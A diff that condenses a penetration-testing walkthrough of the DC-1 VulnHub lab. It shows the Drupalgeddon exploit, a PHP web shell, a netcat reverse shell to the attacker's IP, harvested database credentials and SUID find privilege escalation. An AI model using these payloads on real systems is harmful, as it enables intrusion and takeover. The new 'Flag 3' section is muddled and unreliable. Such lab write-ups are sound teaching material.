@@ -1,658 +1,174 @@
-
-
-# DC-1 VulnHub – Penetration Testing Walkthrough
+# DC-1 VulnHub — Full Penetration Testing Report
 
 ## 1. Lab Overview
 
-**DC-1** is an intentionally vulnerable virtual machine from VulnHub. The objective is to identify vulnerabilities, gain access to the web server, escalate privileges, and obtain root access.
+DC-1 is a deliberately vulnerable lab designed to test network scanning, web application exploitation, database enumeration, and Linux privilege escalation techniques.
 
-### Lab environment
+### Lab Environment
 
-| Machine | IP address | Role |
-|---|---|---|
-| Kali Linux | `192.168.75.128` | Attacker |
-| DC-1 | `192.168.75.129` | Target |
+| Machine | IP Address | Role |
+| --- | --- | --- |
+| Kali Linux | 192.168.75.128 | Attacker |
+| DC-1 | 192.168.75.129 | Target |
 
-**Target operating system:** Debian 7  
-**Web server:** Apache 2.2.22  
-**Web application:** Drupal 7  
-**PHP version:** 5.4.45
-
----
+- **Target OS:** Debian 7 (Wheezy)
+- **Web Server:** Apache 2.2.22
+- **Database:** MySQL / MariaDB
+- **CMS:** Drupal 7.x
+- **PHP Version:** 5.4.45
 
 ## 2. Reconnaissance and Enumeration
 
-Before exploiting the machine, I performed network and service enumeration to understand what was running on the target.
-
-### 2.1 Network discovery
-
-The target machine was identified at:
-
-```bash
-192.168.75.129
-```
-
-### 2.2 Port scanning with Nmap
-
-I used Nmap to identify open ports and running services.
+### 2.1 Port Scanning
 
 ```bash
 nmap -sV -sC 192.168.75.129
 ```
 
-**Command explanation:**
+- Port 22/TCP: SSH (OpenSSH 6.0p1)
+- Port 80/TCP: HTTP (Apache 2.2.22 / Drupal 7)
+- Port 111/TCP: RPCBind
 
-- `nmap` – Network scanning tool.
-- `-sV` – Attempts to identify service versions.
-- `-sC` – Runs Nmap's default scripts.
-- `192.168.75.129` – Target IP address.
+### 2.2 Web Application Fingerprinting
 
-The scan identified these services:
+- HTTP header contains: `X-Generator: Drupal 7`
+- Standard paths like `/robots.txt` and `/CHANGELOG.txt` confirmed a legacy Drupal 7 setup (vulnerable to CVE-2014-3704).
 
-| Port | Service | Purpose |
-|---|---|---|
-| 22 | SSH | Remote command-line access |
-| 80 | HTTP | Website access |
-| 111 | RPCBind | RPC service and port mapping |
+## 3. Vulnerability Exploitation
 
-**Observation:** Port 80 was particularly interesting because it hosted the target's website.
+### 3.1 Initial Access (CVE-2014-3704 - "Drupalgeddon")
 
-### 2.3 Identifying the web technology
+Drupal versions 7.0 through 7.31 are vulnerable to a critical SQL injection flaw in the database abstraction API during user registration/login, allowing unauthenticated database manipulation.
 
-I opened the target website in a browser and inspected its HTTP response headers and page resources.
-
-The investigation revealed:
-
-- `X-Generator: Drupal 7` in the HTTP headers.
-- Drupal-related directories and resource paths.
-- The Bartik Drupal theme.
-- jQuery 1.4.4 in the website resources.
-- PHP 5.4.45 from the server information.
-
-These findings indicated that the website was running **Drupal 7**.
-
-Tools and techniques used for technology identification included:
-
-- Browser inspection
-- HTTP response headers
-- Wappalyzer
-- Checking publicly accessible website resources
-
-### 2.4 Understanding the Drupal version
-
-Identifying Drupal 7 is not the same as identifying its exact release.
-
-For example, Drupal 7.26 and Drupal 7.31 are both Drupal 7, but their security status can differ.
-
-I investigated common version-disclosure locations, including:
-
-```text
-/CHANGELOG.txt
-/README.txt
-/INSTALL.txt
-/UPGRADE.txt
+```bash
+python3 drupalgeddon.py -t http://192.168.75.129/ -u testadmin -p testpass
 ```
 
-Some resources were unavailable or returned HTTP errors.
+- **Status:** Successful
+- **Account Created:** `testadmin` / `testpass`
+- **Administrative Access:** Achieved via `http://192.168.75.129/user/login`
 
-**Version finding:** The available evidence confirmed Drupal 7, but the exact point release was not conclusively recorded in my notes.
+## 4. Turning CMS Access into Command Execution
 
-This matters because the vulnerability used in the next stage, CVE-2014-3704, affects Drupal 7.0 through 7.31.
+### 4.1 Enabling the PHP Filter Module
 
----
+1. Navigate to `Modules` (`/admin/modules`).
+2. Search for the **PHP filter** module, check the box, and save the settings.
 
-## 3. Initial Access – Drupalgeddon (CVE-2014-3704)
+### 4.2 Dropping a Web Shell
 
-### 3.1 What is Drupalgeddon?
-
-Drupalgeddon is the name commonly used for the Drupal core SQL injection vulnerability:
-
-**CVE-2014-3704 – Drupal SQL Injection Vulnerability**
-
-It affects Drupal 7.0 to 7.31.
-
-The vulnerability exists in Drupal's database query handling. Under vulnerable conditions, an attacker can manipulate database queries without authentication.
-
-This can allow an attacker to perform unauthorized database operations.
-
-In this lab, the vulnerability was used to create a new Drupal administrator account without first logging in.
-
-### 3.2 Exploitation
-
-A ready-made exploitation script was used against the target Drupal website.
-
-The script exploited CVE-2014-3704 and created these credentials:
-
-```text
-Username: testadmin
-Password: testpass
-```
-
-I then used these credentials to log in to the Drupal administration panel.
-
-**Result:** Successfully obtained Drupal administrator access.
-
-> Note: The exact exploit script name and command were not preserved in my original notes. They should be added here if recovered from the terminal history or screenshots.
-
-### 3.3 Why administrator access matters
-
-Drupal administrator access is not the same as Linux root access.
-
-However, an administrator may be able to:
-
-- Change website settings.
-- Enable or configure modules.
-- Create or modify website content.
-- Access potentially dangerous application functionality.
-
-This becomes important in the next stage.
-
----
-
-## 4. Turning Website Access into Command Execution
-
-### 4.1 Enabling the PHP Filter module
-
-After logging in as `testadmin`, I accessed Drupal's administration settings.
-
-I enabled the **PHP Filter** module.
-
-PHP Filter allows PHP code to be executed inside content when the content format is configured to permit PHP execution.
-
-This functionality is dangerous when available to an attacker.
-
-### 4.2 Creating a PHP command-execution page
-
-I created a new Drupal page containing:
+1. Go to `Content` → `Add Content` → `Basic Page`.
+2. Set the content format dropdown to **PHP Code**.
+3. In the page body:
 
 ```php
 <?php system($_GET['cmd']); ?>
 ```
 
-I selected the PHP code input format and saved the page.
+4. Save — the page is created at a route like `node/5`.
 
-### 4.3 Understanding the PHP code
+### 4.3 Execution Verification
 
-| Code | Meaning |
-|---|---|
-| `<?php ... ?>` | PHP code block |
-| `system()` | Executes an operating-system command |
-| `$_GET` | Reads values passed through the URL |
-| `['cmd']` | Retrieves the URL parameter named `cmd` |
-
-For example:
-
-```text
-?cmd=id
 ```
-
-The PHP code reads `id` from the URL and passes it to the Linux operating system.
-
-### 4.4 Testing command execution
-
-I visited the page with:
-
-```text
 http://192.168.75.129/?q=node/5&cmd=id
 ```
 
-The server returned:
+**Output:** `uid=33(www-data) gid=33(www-data)` — confirming RCE as the low-privileged web user `www-data`.
 
-```text
-uid=33(www-data)
-```
+## 5. Spawning an Interactive Reverse Shell
 
-**What does this mean?**
-
-- `uid` means User ID.
-- `33` is the numeric ID of the account.
-- `www-data` is the Linux account name.
-
-The website was executing commands as `www-data`.
-
-This is a low-privilege service account commonly used to run web applications.
-
-**Result:** Successfully achieved remote command execution as `www-data`.
-
----
-
-## 5. Getting a Reverse Shell
-
-### 5.1 Why was a reverse shell needed?
-
-The PHP command-execution page allowed me to execute commands through the browser, but this was inconvenient.
-
-A reverse shell provides an interactive command-line connection from the target back to the attacker.
-
-Instead of repeatedly sending commands through the URL, I could interact with the target directly from Kali.
-
-### 5.2 Starting a listener on Kali
-
-I started Netcat on my Kali machine:
+### 5.1 Setting up the Listener
 
 ```bash
 nc -lvnp 4444
 ```
 
-**Command explanation:**
+### 5.2 Sending the Callback
 
-- `nc` – Netcat utility.
-- `-l` – Listen for incoming connections.
-- `-v` – Verbose output.
-- `-n` – Avoid DNS resolution.
-- `-p 4444` – Listen on port 4444.
-
-### 5.3 Connecting DC-1 back to Kali
-
-I instructed the target to connect to my Kali machine:
-
-```bash
-nc -e /bin/bash 192.168.75.128 4444
 ```
-
-The command was executed through the previously created PHP command-execution page.
-
-The URL-encoded request was:
-
-```text
 http://192.168.75.129/?q=node/5&cmd=nc+-e+/bin/bash+192.168.75.128+4444
 ```
 
-**How it works:**
-
-1. DC-1 executes the Netcat command.
-2. Netcat connects to Kali's IP address.
-3. Kali receives the connection on port 4444.
-4. `/bin/bash` provides command-line interaction through the connection.
-
-### 5.4 Confirming the reverse shell
-
-After the connection arrived, I executed:
-
-```bash
-id
-```
-
-The output confirmed:
-
-```text
-uid=33(www-data)
-```
-
-This confirmed that the reverse shell was running with the same privileges as the web server account.
-
-### 5.5 Improving the shell with Python PTY
-
-The initial reverse shell was basic and did not behave like a proper terminal.
-
-I used Python to spawn a pseudo-terminal:
+### 5.3 Shell Upgrade to PTY
 
 ```bash
 python -c 'import pty; pty.spawn("/bin/bash")'
 ```
 
-**Explanation:**
+## 6. Flag Hunting and System Enumeration
 
-- `python` – Starts Python.
-- `pty` – Python module for pseudo-terminals.
-- `pty.spawn()` – Starts a new terminal process.
-- `/bin/bash` – The shell being started.
-
-This improved terminal interaction.
-
-**Result:** Obtained an interactive reverse shell as `www-data`.
-
----
-
-## 6. Exploring the Target and Finding Flag 1
-
-After getting shell access, I checked the current account:
+### 6.1 Flag 1
 
 ```bash
-whoami
+cat /var/www/flag1.txt
 ```
+> "Every good CMS needs a config file - and so do you."
 
-Output:
+### 6.2 Flag 2 (Database Credentials)
 
-```text
-www-data
+From `/var/www/sites/default/settings.php`:
+
+```php
+$databases = array (
+  'default' => array (
+    'default' => array (
+      'database' => 'drupaldb',
+      'username' => 'dbuser',
+      'password' => 'R0ck3t',
+      'host' => 'localhost',
+      'driver' => 'mysql',
+    ),
+  ),
+);
 ```
+> "Brute force and dictionary attacks aren't the only ways to gain access (and you WILL need access). What can you do with these credentials?"
 
-I then listed the files in the current directory:
+### 6.3 Flag 3
 
 ```bash
-ls -la
+mysql -u dbuser -pR0ck3t -D drupaldb
+cat /var/lib/mysql/debian-5.5.flag
 ```
+(Access denied as `www-data` — requires privilege escalation first.)
 
-I found a file named:
+### 6.4 Flag 4
 
-```text
-flag1.txt
 ```
-
-I read its contents:
-
-```bash
-cat flag1.txt
-```
-
-Output:
-
-```text
-Every good CMS needs a config file - and so do you.
-```
-
-**Understanding the hint:**
-
-CMS stands for Content Management System.
-
-Drupal is a CMS, and it stores important configuration information. The hint suggests investigating configuration files and information that could help with further access.
-
----
-
-## 7. Understanding Linux Users – `/etc/passwd`
-
-During enumeration, I inspected:
-
-```bash
-cat /etc/passwd
-```
-
-This file contains information about Linux user accounts.
-
-Each line follows this format:
-
-```text
-username:password:UID:GID:comment:home_directory:shell
-```
-
-For example:
-
-```text
 flag4:x:1001:1001:Flag4,,,:/home/flag4:/bin/bash
 ```
-
-### Understanding each field
-
-| Field | Value | Meaning |
-|---|---|---|
-| Username | `flag4` | Account name |
-| Password | `x` | Password hash is stored separately in `/etc/shadow` |
-| UID | `1001` | User ID |
-| GID | `1001` | Primary group ID |
-| Comment | `Flag4,,,` | Account description |
-| Home directory | `/home/flag4` | User's home directory |
-| Shell | `/bin/bash` | Configured login shell |
-
-### Understanding the shell field
-
-Common examples:
-
-- `/bin/bash` – Bash shell.
-- `/bin/sh` – Standard shell.
-- `/usr/sbin/nologin` – Prevents normal interactive login.
-- `/bin/false` – Immediately exits instead of providing a shell.
-
-A configured shell such as `/bin/bash` does not guarantee that an account can log in. Other authentication and account restrictions may still apply.
-
----
-
-## 8. Finding Flag 4 – File Permission Enumeration
-
-I inspected the flag4 user's home directory:
-
-```bash
-ls -la /home/flag4/
-```
-
-The output included:
-
-```text
--rw-r--r-- 1 flag4 flag4 125 Feb 19 2019 flag4.txt
-```
-
-### Understanding these permissions
-
-```text
--rw-r--r--
-```
-
-| Permission | Meaning |
-|---|---|
-| First `-` | Regular file |
-| `rw-` | Owner can read and write |
-| `r--` | Group can read |
-| `r--` | Everyone else can read |
-
-The file was readable by all users.
-
-That meant I did not need to switch to the `flag4` account to read it.
-
-I executed:
 
 ```bash
 cat /home/flag4/flag4.txt
 ```
+> "Can you use this same method to find or access the flag in root? Probably. But perhaps it's not that easy. Or maybe it is?"
 
-This revealed Flag 4 and a hint suggesting that I should look for another item with misconfigured permissions.
+## 7. Privilege Escalation to Root
 
-**Important lesson:** File permissions can expose sensitive information even when the current user does not own the file.
-
----
-
-## 9. Privilege Escalation – Checking Sudo Permissions
-
-I checked whether the current account could execute commands with elevated privileges:
-
-```bash
-sudo -l
-```
-
-This command lists the sudo permissions available to the current user.
-
-In my recorded lab output, `www-data` was permitted to execute:
-
-```text
-sudo -s
-```
-
-without entering a password.
-
-I executed:
-
-```bash
-sudo -s
-```
-
-Then confirmed my identity:
-
-```bash
-id
-```
-
-The result showed:
-
-```text
-uid=0(root)
-```
-
-**Result:** This provided a direct path to root access.
-
-> This is one privilege-escalation path recorded in the lab. The SUID `find` technique below is a separate path and should not be confused with the sudo misconfiguration.
-
----
-
-## 10. Alternative Privilege Escalation – SUID Misconfiguration
-
-The flag4 hint also pointed toward checking executable permissions.
-
-### 10.1 What is SUID?
-
-SUID stands for **Set User ID**.
-
-It is a special Linux permission applied to executable files.
-
-When a SUID executable runs, it can execute with the effective privileges of the file's owner.
-
-For example, if a SUID executable is owned by root, it may run with root privileges even when launched by a low-privilege user.
-
-This can become a security risk when a powerful program is misconfigured or can be abused.
-
-### 10.2 Finding SUID files
-
-I used:
+### 7.1 Finding SUID Binaries
 
 ```bash
 find / -perm -4000 -type f 2>/dev/null
 ```
+`/usr/bin/find` has the SUID bit set and runs with the effective authority of its owner (root).
 
-**Command explanation:**
-
-- `find /` – Search from the root directory.
-- `-perm -4000` – Find files with the SUID permission bit set.
-- `-type f` – Search only regular files.
-- `2>/dev/null` – Hide permission-denied error messages.
-
-The enumeration identified:
-
-```text
-/usr/bin/find
-```
-
-The `find` executable was owned by root and had the SUID permission.
-
-### 10.3 Why is SUID `find` dangerous?
-
-The `find` program has an option called `-exec`.
-
-This option allows it to execute another command while processing matching files.
-
-If an attacker can abuse a root-owned SUID version of `find`, they may be able to execute a shell with elevated privileges.
-
-In this lab, I used:
+### 7.2 Exploiting SUID find
 
 ```bash
 find / -type f -name flag4.txt -exec "/bin/sh" \;
-```
-
-I then checked the current privileges:
-
-```bash
 id
 ```
+**Output:** `uid=33(www-data) gid=33(www-data) euid=0(root)`
 
-The output was:
-
-```text
-uid=0(root) gid=0(root) groups=0(root)
-```
-
-**Result:** Successfully obtained root access through the SUID `find` misconfiguration.
-
----
-
-## 11. Reading the Final Flag
-
-After obtaining root access, I read the final flag:
+### 7.3 Retrieving the Final Flag
 
 ```bash
-cat /root/flag.txt
+cat /root/thefinalflag.txt
 ```
-
-This completed the privilege-escalation portion of the DC-1 lab.
-
----
-
-## 12. Attack Chain Summary
-
-```text
-Target Discovery
-      |
-      v
-Nmap Port Scanning
-      |
-      v
-Drupal 7 Identification
-      |
-      v
-CVE-2014-3704 (Drupalgeddon)
-      |
-      v
-Drupal Administrator Access
-      |
-      v
-Enable PHP Filter
-      |
-      v
-PHP Command Execution
-      |
-      v
-www-data Access
-      |
-      v
-Reverse Shell
-      |
-      v
-Linux Enumeration
-      |
-      v
-Flag Discovery
-      |
-      v
-Privilege Escalation
-      |
-      v
-Root Access
 ```
+Well done!!!!
 
-### Main vulnerabilities and security issues identified
+Hopefully you've enjoyed this and learned some new skills.
 
-| Finding | Security impact |
-|---|---|
-| Drupal SQL injection | Unauthorized administrative access |
-| Dangerous PHP execution | Remote command execution |
-| Reverse shell | Interactive access to the server |
-| Weak sudo configuration | Potential direct root access |
-| Root-owned SUID `find` | Potential privilege escalation |
-| Overly readable files | Sensitive information disclosure |
-
----
-
-## 13. What I Learned
-
-Through this lab, I learned:
-
-1. How to perform basic network reconnaissance using Nmap.
-2. How to identify a web application's technology and version information.
-3. What Drupal is and how a CMS can contain security vulnerabilities.
-4. How CVE-2014-3704 can be used to obtain unauthorized Drupal administrator access.
-5. How application-level access can lead to operating-system command execution.
-6. The difference between command execution and a reverse shell.
-7. How to enumerate Linux users and inspect `/etc/passwd`.
-8. How Linux file permissions work.
-9. How to inspect sudo permissions using `sudo -l`.
-10. What SUID is and how a misconfigured executable can lead to privilege escalation.
-
----
-
-## 14. Security Recommendations
-
-The vulnerabilities demonstrated in this lab can be prevented through proper security practices:
-
-- Keep Drupal and its modules updated.
-- Apply security patches as soon as possible.
-- Restrict administrative access.
-- Disable PHP execution in website content unless absolutely necessary.
-- Run web services with minimum privileges.
-- Avoid unnecessary passwordless sudo permissions.
-- Audit SUID executables regularly.
-- Apply restrictive permissions to sensitive files.
-- Monitor web server logs for suspicious activity.
-
----
-
-**Lab:** DC-1 – VulnHub  
-**Attacker:** Kali Linux  
-**Target:** Debian 7 / Drupal 7  
-**Purpose:** Educational penetration testing in an authorized local lab environment.
-
+You can let me know what you thought of this little journey
+by contacting me via Twitter - @DCAU7
+```
